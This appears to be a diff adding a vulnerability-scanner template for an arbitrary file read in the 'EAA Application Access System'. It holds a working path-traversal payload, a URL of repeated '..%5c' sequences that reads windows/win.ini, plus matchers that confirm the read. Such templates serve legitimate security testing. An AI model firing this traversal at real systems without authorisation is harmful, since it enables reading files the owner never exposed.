@@ -1,0 +1,30 @@
+id: eaa-app-lfi
+info:
+  name: EAA Application Access System - Arbitary File Read
+  severity: high
+  tags:
+  - eaa
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c/windows/win.ini'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - bit app support
+    - fonts
+    - extensions
+  - type: word
+    part: header
+    condition: and
+    words:
+    - application/octet-stream
+    - filename=win.ini
+  - type: status
+    status:
+    - 200
